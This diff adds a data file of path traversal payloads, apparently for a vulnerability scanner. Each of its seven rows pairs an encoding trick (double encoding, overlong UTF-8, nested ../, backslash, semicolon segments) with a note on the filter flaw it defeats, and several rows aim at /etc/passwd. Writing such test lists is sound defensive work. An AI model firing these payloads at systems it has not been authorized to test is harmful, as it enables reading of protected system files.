@@ -1,0 +1,8 @@
+id	applies	depth	risk	payload	oracle	oracle_arg	why
+double-encoded-slash	FilePath	standard	critical	..%252f..%252f..%252fetc%252fpasswd	judge		a decoder that runs twice turns %252f into / *after* validation already saw a harmless %25
+nested-sequence	FilePath	deep	critical	....//....//....//etc/passwd	judge		a filter that deletes one ../ splices the remaining characters back into a working traversal
+overlong-utf8-slash	FilePath	deep	critical	..%c0%af..%c0%af..%c0%afetc/passwd	judge		overlong UTF-8 encoding of /: rejected by a strict UTF-8 validator, decoded by a lenient one
+backslash-separator	FilePath	standard	critical	..\..\..\windows\win.ini	judge		backslash separator that a /-only blocklist never matches, on a Windows target
+encoded-dot	FilePath	standard	high	%2e%2e/%2e%2e/%2e%2e/etc/hosts	judge		percent-encoded dot: blocklists matching the literal two dots miss it
+path-parameter-semi	FilePath	deep	high	..;/..;/..;/etc/hosts	judge		some frameworks truncate the segment at ';' before routing, so '..;' reaches the parent
+absolute-path	FilePath	standard	high	/etc/hosts	judge		sent unmodified, to separate 'traversal blocked' from 'this parameter never names a file at all'
